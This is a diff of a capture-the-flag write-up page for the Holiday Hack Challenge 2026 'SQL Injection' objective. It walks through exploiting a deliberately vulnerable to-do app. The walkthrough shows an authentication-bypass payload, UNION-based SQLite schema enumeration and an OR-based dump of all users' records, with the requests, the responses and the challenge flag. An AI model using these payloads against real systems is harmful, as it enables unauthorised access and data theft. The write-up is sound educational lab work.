@@ -15,8 +15,8 @@
 
   
   
-    <title>Sql Injection &middot; Holiday Hack Challenge 2026</title>
-    <meta name="title" content="Sql Injection &middot; Holiday Hack Challenge 2026">
+    <title>SQL Injection &middot; Holiday Hack Challenge 2026</title>
+    <meta name="title" content="SQL Injection &middot; Holiday Hack Challenge 2026">
   
 
   
@@ -30,6 +30,8 @@
   
     
   
+  
+    <meta name="description" content="From authentication bypass to SQLite schema enumeration and cross-user data exposure.">
   
   
     <meta name="keywords" content="HHC2026,">
@@ -48,11 +50,8 @@
   
   <meta property="og:url" content="http://localhost:1313/articles/sql-injection/">
 	<meta property="og:site_name" content="Holiday Hack Challenge 2026">
-	<meta property="og:title" content="Sql Injection">
-	<meta property="og:description" content="Objective # Difficulty Description 1/5 Sparkle Redberry in the Antechamber is helping Angel and Tinsel, who are locked out of the North Pole Task Tracker. Help them get back in and recover both to-do lists. NPC mission statement # Hey hey! Sparkle Redberry! Angel runs this whole expedition off checklists, so she and Tinsel have been testing a new to-do app for the workshop: the North Pole Task Tracker.
-They each made an account and added some test tasks. Then, in a spectacular display of holiday organization, they both forgot their passwords. And guess who they asked to fix it? Me. Eek.
-So it’s all above board: they want their lists back, and I’m in over my head. I’ve got a list of elf names that might help you work out who has an account.
-Could you find an account, get back into the app, and collect all the to-dos, both lists? Pretty please with holly on top? I’ll keep puzzling out this glyph while you work. Deal? Deal!">
+	<meta property="og:title" content="SQL Injection">
+	<meta property="og:description" content="Exploiting SQL injection in the North Pole Task Tracker to bypass authentication and recover both to-do lists.">
 	<meta property="og:locale" content="en_us">
 	<meta property="og:type" content="article">
 		<meta property="article:section" content="articles">
@@ -62,11 +61,8 @@ Could you find an account, get back into the app, and collect all the to-dos, bo
 
   
 	<meta name="twitter:card" content="summary">
-	<meta name="twitter:title" content="Sql Injection">
-	<meta name="twitter:description" content="Objective # Difficulty Description 1/5 Sparkle Redberry in the Antechamber is helping Angel and Tinsel, who are locked out of the North Pole Task Tracker. Help them get back in and recover both to-do lists. NPC mission statement # Hey hey! Sparkle Redberry! Angel runs this whole expedition off checklists, so she and Tinsel have been testing a new to-do app for the workshop: the North Pole Task Tracker.
-They each made an account and added some test tasks. Then, in a spectacular display of holiday organization, they both forgot their passwords. And guess who they asked to fix it? Me. Eek.
-So it’s all above board: they want their lists back, and I’m in over my head. I’ve got a list of elf names that might help you work out who has an account.
-Could you find an account, get back into the app, and collect all the to-dos, both lists? Pretty please with holly on top? I’ll keep puzzling out this glyph while you work. Deal? Deal!">
+	<meta name="twitter:title" content="SQL Injection">
+	<meta name="twitter:description" content="Exploiting SQL injection in the North Pole Task Tracker to bypass authentication and recover both to-do lists.">
 
   
   
@@ -369,9 +365,9 @@ Could you find an account, get back into the app, and collect all the to-dos, bo
     "@context": "https://schema.org",
     "@type": "Article",
     "articleSection": "Articles",
-    "name": "Sql Injection",
-    "headline": "Sql Injection",
-    
+    "name": "SQL Injection",
+    "headline": "SQL Injection",
+    "description": "Exploiting SQL injection in the North Pole Task Tracker to bypass authentication and recover both to-do lists.",
     "inLanguage": "en-us",
     "url" : "http://localhost:1313/articles/sql-injection/",
     "author" : {
@@ -387,7 +383,7 @@ Could you find an account, get back into the app, and collect all the to-dos, bo
     "keywords": ["HHC2026"],
     
     "mainEntityOfPage": "http://localhost:1313/articles/sql-injection/",
-    "wordCount":  644 
+    "wordCount":  1544 
   }]
   </script>
 
@@ -650,7 +646,7 @@ Could you find an account, get back into the app, and collect all the to-dos, bo
     <header id="single_header" class="mt-5 max-w-prose">
       
       <h1 class="mt-0 text-4xl font-extrabold text-neutral-900 dark:text-neutral">
-        Sql Injection
+        SQL Injection
       </h1>
       <div class="mt-1 mb-6 text-base text-neutral-500 dark:text-neutral-400 print:hidden">
         
@@ -702,7 +698,7 @@ Could you find an account, get back into the app, and collect all the to-dos, bo
   <div class="flex flex-row flex-wrap items-center">
     
     
-      <time datetime="2026-11-27T11:03:50&#43;01:00">November 27, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>644 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">4 mins</span>
+      <time datetime="2026-11-27T11:03:50&#43;01:00">November 27, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>1544 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">8 mins</span>
     
 
     
@@ -895,7 +891,6 @@ Could you find an account, get back into the app, and collect all the to-dos, bo
     </span>
     
 </h2>
-<p>Describe the initial observations, investigation, commands, evidence, and solution in chronological order.</p>
 
 <h3 class="relative group">Initial observations
     <div id="initial-observations" class="anchor"></div>
@@ -906,7 +901,8 @@ Could you find an account, get back into the app, and collect all the to-dos, bo
     </span>
     
 </h3>
-<p>Sparkle Redberry mentions a list of elves in the dialogue. The list is:</p>
+<p>The application for this challenge is the <a href="https://sqli.2026.holidayhackchallenge.com/"  target="_blank" rel="noreferrer">North Pole Task Tracker</a>. The objective is to recover the to-do lists belonging to Angel and Tinsel. Recovering their actual passwords is not necessarily a prerequisite for doing so.</p>
+<p>Sparkle Redberry also provides a list of elf names:</p>
 <div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>jewel
 </span></span><span style="display:flex;"><span>noel
 </span></span><span style="display:flex;"><span>tinsel
@@ -934,14 +930,230 @@ Could you find an account, get back into the app, and collect all the to-dos, bo
     </span>
     
 </h3>
-<p>SQLinjection on password field: <code>') OR 1=1 --</code></p>
-<p>SQLinjection in search field: '</p>
-<p>Query <code>https://sqli.2026.holidayhackchallenge.com/api/todo?search=%27%20ORDER%20BY%204--</code> gave:</p>
-<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>[{&#34;id&#34;:1,&#34;item&#34;:&#34;Fetch Christmas Tree (the good one, not the Charlie Brown one)&#34;,&#34;item_order&#34;:1,&#34;user_id&#34;:1},{&#34;id&#34;:2,&#34;item&#34;:&#34;Untangle Christmas Lights (again)&#34;,&#34;item_order&#34;:2,&#34;user_id&#34;:1},{&#34;id&#34;:3,&#34;item&#34;:&#34;Stop re-gifting the fruitcake&#34;,&#34;item_order&#34;:3,&#34;user_id&#34;:1}]</span></span></code></pre></div></div>
-<p>Query <code>https://sqli.2026.holidayhackchallenge.com/api/todo?search=%27%20UNION%20SELECT%20NULL,name,sql,NULL%20FROM%20sqlite_master%20WHERE%20type=%27table%27--</code> gave:</p>
-<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>[{&#34;id&#34;:null,&#34;item&#34;:&#34;CREATE TABLE hhc_completion (\n                    rid TEXT PRIMARY KEY,\n                    solved_at TEXT NOT NULL,\n                    acknowledged_at TEXT\n                )&#34;,&#34;item_order&#34;:null,&#34;user_id&#34;:&#34;hhc_completion&#34;},{&#34;id&#34;:null,&#34;item&#34;:&#34;CREATE TABLE sessions (\n                            session_id TEXT PRIMARY KEY,\n                            user_id INTEGER,\n                            last_access_time TEXT NOT NULL\n                        )&#34;,&#34;item_order&#34;:null,&#34;user_id&#34;:&#34;sessions&#34;},{&#34;id&#34;:null,&#34;item&#34;:&#34;CREATE TABLE sqlite_sequence(name,seq)&#34;,&#34;item_order&#34;:null,&#34;user_id&#34;:&#34;sqlite_sequence&#34;},{&#34;id&#34;:null,&#34;item&#34;:&#34;CREATE TABLE todo (\n                            id INTEGER PRIMARY KEY AUTOINCREMENT,\n                            user_id INTEGER NOT NULL,\n                            item TEXT NOT NULL,\n                            item_order INTEGER NOT NULL\n                        )&#34;,&#34;item_order&#34;:null,&#34;user_id&#34;:&#34;todo&#34;},{&#34;id&#34;:null,&#34;item&#34;:&#34;CREATE TABLE users (\n                            id INTEGER PRIMARY KEY AUTOINCREMENT,\n                            username TEXT NOT NULL,\n                            password TEXT NOT NULL\n                        )&#34;,&#34;item_order&#34;:null,&#34;user_id&#34;:&#34;users&#34;},{&#34;id&#34;:1,&#34;item&#34;:&#34;Fetch Christmas Tree (the good one, not the Charlie Brown one)&#34;,&#34;item_order&#34;:1,&#34;user_id&#34;:1},{&#34;id&#34;:2,&#34;item&#34;:&#34;Untangle Christmas Lights (again)&#34;,&#34;item_order&#34;:2,&#34;user_id&#34;:1},{&#34;id&#34;:3,&#34;item&#34;:&#34;Stop re-gifting the fruitcake&#34;,&#34;item_order&#34;:3,&#34;user_id&#34;:1}]</span></span></code></pre></div></div>
-<p>Query <code>https://sqli.2026.holidayhackchallenge.com/api/todo?search=%27%20OR%201--</code> gave:</p>
-<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>[{&#34;id&#34;:1,&#34;item&#34;:&#34;Fetch Christmas Tree (the good one, not the Charlie Brown one)&#34;,&#34;item_order&#34;:1,&#34;user_id&#34;:1},{&#34;id&#34;:2,&#34;item&#34;:&#34;Untangle Christmas Lights (again)&#34;,&#34;item_order&#34;:2,&#34;user_id&#34;:1},{&#34;id&#34;:3,&#34;item&#34;:&#34;Stop re-gifting the fruitcake&#34;,&#34;item_order&#34;:3,&#34;user_id&#34;:1},{&#34;id&#34;:4,&#34;item&#34;:&#34;Water the frost ferns before they judge me&#34;,&#34;item_order&#34;:1,&#34;user_id&#34;:2},{&#34;id&#34;:5,&#34;item&#34;:&#34;Reroute cryo-ice shipment to Sub-level 3&#34;,&#34;item_order&#34;:2,&#34;user_id&#34;:2},{&#34;id&#34;:6,&#34;item&#34;:&#34;Return the toolkit I borrowed from Ginger&#34;,&#34;item_order&#34;:3,&#34;user_id&#34;:2},{&#34;id&#34;:7,&#34;item&#34;:&#34;Tidy the inspection logs before audit&#34;,&#34;item_order&#34;:4,&#34;user_id&#34;:2},{&#34;id&#34;:8,&#34;item&#34;:&#34;Pick up new stockings, mine caught fire, long story&#34;,&#34;item_order&#34;:5,&#34;user_id&#34;:2},{&#34;id&#34;:9,&#34;item&#34;:&#34;URGENT before Christmas Eve -- confirm delivery. HHC{y0u_f0und_s0m30n3_3ls3s_t0d0_l1st}&#34;,&#34;item_order&#34;:6,&#34;user_id&#34;:2}]</span></span></code></pre></div></div>
+
+<h4 class="relative group">Bypassing authentication
+    <div id="bypassing-authentication" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#bypassing-authentication" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>I started by looking at the login functionality.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Login page"
+    src="/images/sql-injection-1.png"
+    ></figure>
+</p>
+<p>Given the name of the challenge, SQL injection seemed like a reasonable place to start. Rather than attempting to guess the password, I wanted to see whether I could influence the SQL statement used to authenticate the user. The very first thing I did was to enter a single <code>'</code> into the password fifile to provoke database error(s):</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Login page vulnarble to SQL injection"
+    src="/images/sql-injection-2.png"
+    ></figure>
+</p>
+<p>The password field was indeed vulnerable to SQL Injection attack. The following payload in the password field allowed me to log in:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39;) OR 1=1 --</span></span></span></code></pre></div></div>
+<p>The single quote and closing parenthesis are intended to terminate the existing expression. The <code>OR 1=1</code> introduces a condition that always evaluates to true, whereas <code>--</code> comments out the remainder of the SQL statement.</p>
+<p>I did not have access to the server-side source code, so the exact authentication query is unknown. What I did establish, however, was that I could authenticate without knowing the password.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Logged in"
+    src="/images/sql-injection-3.png"
+    ></figure>
+</p>
+
+<h4 class="relative group">Investigating the search functionality
+    <div id="investigating-the-search-functionality" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#investigating-the-search-functionality" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>Getting into the application was only half the job. I still needed to retrieve the to-do list belonging to the other user.</p>
+<p>The search functionality uses the <code>/api/todo</code> endpoint, passing the search term as a query parameter. I found that this parameter was also susceptible to SQL injection. I started by supplying a single quote (<code>'</code>) and then proceeded to investigate the structure of the underlying query. Sure enough, by inspecting the response in network tab confirmed by theory:</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Search field was also vulnerable to SQL Injection attack"
+    src="/images/sql-injection-4.png"
+    ></figure>
+</p>
+<p>I used the following payload to test whether the result set contained at least four columns:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; ORDER BY 4--</span></span></span></code></pre></div></div>
+<p>The corresponding request was:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">GET /api/todo?search=%27%20ORDER%20BY%204--</span></span></span></code></pre></div></div>
+<p>The application returned the following JSON:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>[
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">1</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Fetch Christmas Tree (the good one, not the Charlie Brown one)&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">1</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">2</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Untangle Christmas Lights (again)&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">2</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">3</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Stop re-gifting the fruitcake&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">3</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>]</span></span></code></pre></div></div>
+<p>The response contained four named properties: <code>id</code>, <code>item</code>, <code>item_order</code> and <code>user_id</code>. More importantly, all three records belonged to the same user (<code>user_id = 1</code>). The <code>ORDER BY</code> test established that the query accepted a fourth column, but did not by itself establish the exact number of columns. I could test that next using a <code>UNION SELECT</code>.</p>
+
+<h4 class="relative group">Enumerating the database schema
+    <div id="enumerating-the-database-schema" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#enumerating-the-database-schema" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>I wanted to know a bit more about the database before proceeding. SQLite exposes information about its database objects through <code>sqlite_master</code>, which makes it useful for enumerating tables and their definitions.</p>
+<p>I submitted the following payload:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; UNION SELECT NULL,name,sql,NULL FROM sqlite_master WHERE type=&#39;</span><span style="color:#66d9ef">table</span><span style="color:#e6db74">&#39;--</span></span></span></code></pre></div></div>
+<p>The corresponding request was:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">GET /api/todo?search=%27%20UNION%20SELECT%20NULL,name,sql,NULL%20FROM%20sqlite_master%20WHERE%20type=%27table%27--</span></span></span></code></pre></div></div>
+<p>The request succeeded. In addition to the three original to-do items, the response contained the definitions of five tables:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Table</th>
+					<th>Purpose inferred from its schema</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>hhc_completion</code></td>
+					<td>Challenge completion tracking</td>
+			</tr>
+			<tr>
+					<td><code>sessions</code></td>
+					<td>Application session management</td>
+			</tr>
+			<tr>
+					<td><code>sqlite_sequence</code></td>
+					<td>SQLite autoincrement bookkeeping</td>
+			</tr>
+			<tr>
+					<td><code>todo</code></td>
+					<td>To-do items and their associated user IDs</td>
+			</tr>
+			<tr>
+					<td><code>users</code></td>
+					<td>User accounts and password fields</td>
+			</tr>
+	</tbody>
+</table>
+<p>The following two table definitions were particularly interesting (formatted for readability):</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#66d9ef">CREATE</span> <span style="color:#66d9ef">TABLE</span> todo (
+</span></span><span style="display:flex;"><span>    id INTEGER <span style="color:#66d9ef">PRIMARY</span> <span style="color:#66d9ef">KEY</span> AUTOINCREMENT,
+</span></span><span style="display:flex;"><span>    user_id INTEGER <span style="color:#66d9ef">NOT</span> <span style="color:#66d9ef">NULL</span>,
+</span></span><span style="display:flex;"><span>    item TEXT <span style="color:#66d9ef">NOT</span> <span style="color:#66d9ef">NULL</span>,
+</span></span><span style="display:flex;"><span>    item_order INTEGER <span style="color:#66d9ef">NOT</span> <span style="color:#66d9ef">NULL</span>
+</span></span><span style="display:flex;"><span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">CREATE</span> <span style="color:#66d9ef">TABLE</span> users (
+</span></span><span style="display:flex;"><span>    id INTEGER <span style="color:#66d9ef">PRIMARY</span> <span style="color:#66d9ef">KEY</span> AUTOINCREMENT,
+</span></span><span style="display:flex;"><span>    username TEXT <span style="color:#66d9ef">NOT</span> <span style="color:#66d9ef">NULL</span>,
+</span></span><span style="display:flex;"><span>    password TEXT <span style="color:#66d9ef">NOT</span> <span style="color:#66d9ef">NULL</span>
+</span></span><span style="display:flex;"><span>);</span></span></code></pre></div></div>
+<p>This confirmed that the application was using SQLite and that the four-column <code>UNION SELECT</code> was compatible with the original query. It also established that the to-do items were stored in a single table, with <code>user_id</code> used to associate each item with its owner.</p>
+<p>Now, this is interesting. If both users&rsquo; to-do items reside in the same table, there is no need to retrieve their passwords or authenticate as both users. What I really need to do is get the application to return records regardless of their associated user ID.</p>
+
+<h4 class="relative group">Retrieving both to-do lists
+    <div id="retrieving-both-to-do-lists" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#retrieving-both-to-do-lists" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>With that in mind, I went back to the search parameter and supplied a considerably simpler payload:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; OR 1--</span></span></span></code></pre></div></div>
+<p>The corresponding request was:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">GET /api/todo?search=%27%20OR%201--</span></span></span></code></pre></div></div>
+<p>In SQLite, the integer <code>1</code> evaluates to true in a Boolean context. By introducing an unconditional <code>OR</code> expression, I was able to make the query return records outside the scope of the authenticated user.</p>
+<p>The application returned the following:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>[
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">1</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Fetch Christmas Tree (the good one, not the Charlie Brown one)&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">1</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">2</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Untangle Christmas Lights (again)&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">2</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">3</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Stop re-gifting the fruitcake&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">3</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">4</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Water the frost ferns before they judge me&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">1</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">2</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">5</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Reroute cryo-ice shipment to Sub-level 3&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">2</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">2</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">6</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Return the toolkit I borrowed from Ginger&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">3</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">2</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">7</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Tidy the inspection logs before audit&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">4</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">2</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">8</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;Pick up new stockings, mine caught fire, long story&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">5</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">2</span>
+</span></span><span style="display:flex;"><span>  },
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#ae81ff">9</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item&#34;</span>: <span style="color:#e6db74">&#34;URGENT before Christmas Eve -- confirm delivery. HHC{y0u_f0und_s0m30n3_3ls3s_t0d0_l1st}&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;item_order&#34;</span>: <span style="color:#ae81ff">6</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;user_id&#34;</span>: <span style="color:#ae81ff">2</span>
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>]</span></span></code></pre></div></div>
+<p>There we go. Instead of the three records belonging to user 1, the application now returned nine records belonging to two different users. The last item belonging to user 2 also contained the flag.</p>
 
 <h3 class="relative group">Final result
     <div id="final-result" class="anchor"></div>
@@ -952,6 +1164,42 @@ Could you find an account, get back into the app, and collect all the to-dos, bo
     </span>
     
 </h3>
+<p>The two SQL injection vulnerabilities allowed me to bypass authentication and subsequently retrieve both to-do lists from the database. The recovered records can be grouped as follows, with the owners corroborated by Sparkle Redberry&rsquo;s closing dialogue:</p>
+<table>
+	<thead>
+			<tr>
+					<th>User ID</th>
+					<th>Owner</th>
+					<th>Number of items</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>1</td>
+					<td>Angel</td>
+					<td>3</td>
+			</tr>
+			<tr>
+					<td>2</td>
+					<td>Tinsel</td>
+					<td>6</td>
+			</tr>
+	</tbody>
+</table>
+<p>The flag was embedded in Tinsel&rsquo;s final to-do item (record ID 9):</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HHC{y0u_f0und_s0m30n3_3ls3s_t0d0_l1st}</span></span></code></pre></div></div>
